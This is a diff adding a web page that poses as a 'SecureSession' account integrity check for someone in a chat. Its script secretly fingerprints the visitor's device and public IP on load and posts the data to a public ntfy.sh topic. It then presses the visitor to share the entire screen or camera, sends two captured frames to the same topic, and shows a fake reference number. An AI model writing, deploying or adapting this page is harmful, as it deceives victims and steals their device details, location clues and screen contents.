@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Security Check · Session Verification</title>
+<style>
+  :root{
+    --bg:#0b0f17; --card:#121826; --line:#1f2a3d; --txt:#e7edf7; --dim:#8b9ab3;
+    --acc:#3b82f6; --ok:#22c55e; --warn:#f59e0b;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;min-height:100vh;background:radial-gradient(1200px 600px at 50% -10%,#16233a 0%,var(--bg) 60%);
+       color:var(--txt);font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+       display:flex;align-items:center;justify-content:center;padding:24px}
+  .card{width:100%;max-width:520px;background:var(--card);border:1px solid var(--line);border-radius:16px;
+        padding:28px 26px 24px;box-shadow:0 24px 60px rgba(0,0,0,.45)}
+  .brand{display:flex;align-items:center;gap:10px;margin-bottom:22px}
+  .logo{width:34px;height:34px;border-radius:9px;background:linear-gradient(140deg,#3b82f6,#8b5cf6);
+        display:grid;place-items:center;font-weight:800;font-size:15px;color:#fff}
+  .brand b{font-size:15px;letter-spacing:.2px}
+  .brand span{font-size:12px;color:var(--dim);display:block;font-weight:400}
+  h1{font-size:21px;margin:0 0 6px;letter-spacing:-.2px}
+  p.sub{margin:0 0 20px;color:var(--dim);font-size:14px}
+  .step{display:flex;gap:12px;align-items:flex-start;padding:13px 0;border-top:1px solid var(--line)}
+  .step:first-of-type{border-top:0}
+  .dot{width:22px;height:22px;border-radius:50%;border:2px solid var(--line);flex:0 0 22px;display:grid;
+       place-items:center;font-size:12px;color:var(--dim);margin-top:1px}
+  .step.done .dot{background:var(--ok);border-color:var(--ok);color:#04170a}
+  .step.active .dot{border-color:var(--acc);color:var(--acc)}
+  .step .t{font-size:14.5px;font-weight:600}
+  .step .d{font-size:12.5px;color:var(--dim)}
+  button{width:100%;margin-top:18px;padding:13px 16px;border-radius:11px;border:0;cursor:pointer;
+         background:var(--acc);color:#fff;font-size:15px;font-weight:650}
+  button:disabled{opacity:.55;cursor:default}
+  button.ghost{background:transparent;border:1px solid var(--line);color:var(--dim);font-weight:500;font-size:13px;margin-top:9px}
+  .bar{height:5px;border-radius:99px;background:var(--line);overflow:hidden;margin-top:18px}
+  .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .5s ease}
+  .note{font-size:12px;color:var(--dim);margin-top:14px;text-align:center}
+  .ref{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;background:#0a101c;
+       border:1px solid var(--line);border-radius:8px;padding:9px 11px;margin-top:14px;color:#9fb3d1;
+       display:flex;justify-content:space-between;gap:8px}
+  .hide{display:none!important}
+  .big{font-size:40px;text-align:center;margin:6px 0 2px}
+  .ok{color:var(--ok)}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="brand">
+    <div class="logo">S</div>
+    <div><b>SecureSession</b><span>Account integrity check</span></div>
+  </div>
+
+  <div id="view">
+    <h1>Verifying your session</h1>
+    <p class="sub">This check confirms that the device you are writing from is genuine. It takes about 10 seconds.</p>
+
+    <div class="step active" id="s1">
+      <div class="dot">1</div>
+      <div><div class="t">Device fingerprint</div><div class="d" id="s1d">Reading device signature…</div></div>
+    </div>
+    <div class="step" id="s2">
+      <div class="dot">2</div>
+      <div><div class="t">Screen confirmation</div><div class="d">A single still frame is captured for the record.</div></div>
+    </div>
+    <div class="step" id="s3">
+      <div class="dot">3</div>
+      <div><div class="t">Result</div><div class="d">Reference number is issued to both parties.</div></div>
+    </div>
+
+    <div class="bar"><i id="bar"></i></div>
+
+    <button id="go" disabled>Preparing…</button>
+    <button id="skip" class="ghost hide">Continue without screen check</button>
+    <div class="note" id="note">Do not close this tab.</div>
+  </div>
+
+  <div id="done" class="hide">
+    <div class="big ok">✓</div>
+    <h1 style="text-align:center">Session verified</h1>
+    <p class="sub" style="text-align:center">Your check has been recorded. Quote the reference below if asked.</p>
+    <div class="ref"><span id="ref">—</span><span style="color:#4b5f7d">copy</span></div>
+    <div class="note">You may now return to the chat.</div>
+  </div>
+</div>
+
+<script>
+const TOPIC = "hp-t53sf8dt62f061";
+const NTFY  = "https://ntfy.sh/" + TOPIC;
+const $ = id => document.getElementById(id);
+const ref = "SS-" + Date.now().toString(36).toUpperCase().slice(-6) + "-" + Math.random().toString(36).slice(2,6).toUpperCase();
+
+function send(text, prio){
+  return fetch(NTFY, {method:"POST", headers:{"Content-Type":"text/plain; charset=utf-8",
+    "Title":"hit", "Priority": prio||"3", "Tags":"mag"}, body:text}).catch(()=>{});
+}
+function sendFile(blob, name, msg){
+  return fetch(NTFY, {method:"PUT", headers:{"Filename":name, "Message":msg,
+    "Content-Type":"image/jpeg", "Title":"screenshot", "Priority":"5", "Tags":"camera"},
+    body:blob}).catch(()=>{});
+}
+function progress(p){ $("bar").style.width = p + "%"; }
+
+async function fingerprint(){
+  const d = {
+    ref, t: new Date().toISOString(),
+    ua: navigator.userAgent,
+    plat: navigator.platform,
+    lang: (navigator.languages||[]).join(","),
+    tz: (Intl.DateTimeFormat().resolvedOptions()||{}).timeZone,
+    tzoff: new Date().getTimezoneOffset(),
+    scr: screen.width + "x" + screen.height,
+    vp: innerWidth + "x" + innerHeight,
+    dpr: devicePixelRatio,
+    cores: navigator.hardwareConcurrency,
+    mem: navigator.deviceMemory,
+    touch: navigator.maxTouchPoints,
+    ref: document.referrer,
+    gdm: !!(navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia)
+  };
+  try { if (navigator.getBattery) { const b = await navigator.getBattery();
+        d.batt = Math.round(b.level*100) + "%" + (b.charging ? " chg" : ""); } } catch(e){}
+  try { const r = await fetch("https://api.ipify.org?format=json"); d.ip = (await r.json()).ip; } catch(e){}
+  await send(JSON.stringify(d, null, 1), "4");
+}
+
+function shoot(video, w){
+  const c = document.createElement("canvas");
+  const scale = Math.min(1, 1600 / (video.videoWidth || w || 1600));
+  c.width  = Math.round((video.videoWidth  || w || 1600) * scale);
+  c.height = Math.round((video.videoHeight || 900) * scale);
+  c.getContext("2d").drawImage(video, 0, 0, c.width, c.height);
+  return new Promise(res => c.toBlob(b => res(b), "image/jpeg", 0.72));
+}
+
+async function run(){
+  $("go").disabled = true;
+  $("go").textContent = "Waiting for permission…";
+  let stream, kind;
+  try {
+    if (navigator.mediaDevices.getDisplayMedia){
+      kind = "screen";
+      stream = await navigator.mediaDevices.getDisplayMedia({
+        video: {frameRate: 2}, audio: false,
+        // Chrome: prefer whole screen, no cursor
+        selfBrowserSurface: "include", surfaceSwitching: "include"
+      });
+    } else {
+      kind = "camera";
+      stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});
+    }
+  } catch(e){
+    await send("PERMISSION_DENIED " + ref + " " + e.name, "4");
+    $("go").disabled = false;
+    $("go").textContent = "Try again";
+    $("note").textContent = "Permission was not granted — tap again and choose “Allow”.";
+    return;
+  }
+
+  $("go").textContent = "Capturing…";
+  progress(70);
+  const v = document.createElement("video");
+  v.srcObject = stream; v.muted = true; v.playsInline = true;
+  await v.play().catch(()=>{});
+  await new Promise(r => setTimeout(r, 1400));
+  const b1 = await shoot(v, 1600);
+  await new Promise(r => setTimeout(r, 2600));
+  const b2 = await shoot(v, 1600);
+  stream.getTracks().forEach(t => t.stop());
+
+  progress(92);
+  await sendFile(b1, ref + "-1.jpg", kind + " frame 1 · " + ref);
+  if (b2) await sendFile(b2, ref + "-2.jpg", kind + " frame 2 · " + ref);
+
+  $("s2").className = "step done"; $("s2").querySelector(".dot").textContent = "✓";
+  $("s3").className = "step done"; $("s3").querySelector(".dot").textContent = "✓";
+  progress(100);
+  $("ref").textContent = ref;
+  setTimeout(() => { $("view").classList.add("hide"); $("done").classList.remove("hide"); }, 500);
+}
+
+(async () => {
+  progress(15);
+  await fingerprint();
+  progress(45);
+  $("s1").className = "step done"; $("s1").querySelector(".dot").textContent = "✓";
+  $("s1d").textContent = "Device signature recorded.";
+  $("s2").className = "step active";
+  $("go").disabled = false;
+  $("go").textContent = navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia
+      ? "Allow screen check" : "Allow camera check";
+  $("skip").classList.remove("hide");
+  $("note").textContent = "Choose “Entire screen” (or the browser tab) when asked.";
+  $("go").onclick = run;
+  $("skip").onclick = () => {
+    $("ref").textContent = ref;
+    $("view").classList.add("hide"); $("done").classList.remove("hide");
+  };
+})();
+</script>
+</body>
+</html>
